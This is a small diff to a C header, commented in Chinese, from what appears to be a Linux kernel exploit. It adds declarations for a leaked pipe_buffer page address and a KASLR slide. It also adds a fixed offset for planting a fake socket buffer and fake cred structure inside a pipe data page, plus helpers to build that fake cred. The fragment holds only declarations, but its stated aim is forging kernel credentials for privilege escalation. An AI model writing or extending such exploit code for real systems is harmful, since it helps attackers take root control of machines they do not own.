@@ -65,6 +65,13 @@ extern int      g_race_q_cpu;   /* q 车道所在 CPU（L/V fclone 分配地） 
 extern int      g_aux_tx;       /* aux pair（leak 用） */
 extern int      g_aux_rx;
 extern uint64_t g_kaslr_slide;
+extern uint64_t g_leak_pipe_page;   /* leak 读到的 pipe_buffer[0].page */
+extern int      g_leak_pipes_alive; /* leak 成功后 pipe 保留（fake cred 寄居页） */
+
+/* land 路径 B：fake skb+cred 放在 pipe 数据页内固定偏移处 */
+#define UAR_FAKE_PAGE_OFF 0x400U
+void uar_build_fake_cred(unsigned char *dst, uint64_t slide);
+void uar_leak_retire_pipes(void);
 extern unsigned g_filter_len;   /* 热 cBPF 实际长度（按 optmem_max 自适应） */
 
 struct sock_filter;
